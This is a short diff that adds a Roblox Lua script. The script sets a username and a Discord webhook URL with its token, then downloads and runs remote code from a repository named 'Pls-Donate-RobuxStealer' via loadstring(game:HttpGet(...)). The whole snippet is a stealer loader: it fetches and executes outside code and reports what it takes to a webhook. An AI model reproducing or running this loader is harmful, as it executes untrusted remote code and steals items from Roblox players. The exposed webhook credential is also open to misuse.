@@ -1,0 +1,4 @@
+Username = "memastermajd111"
+Webhook = "https://discord.com/api/webhooks/1429699899435253811/F5ZdHS2E70iFNEht3K1aNHD_pdNuVNUYC45JohtF6X1Iv081pgZQ2h7zuXHsxmKAz_52"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/UrbanDEV0/Pls-Donate-RobuxStealer/refs/heads/main/lua"))()
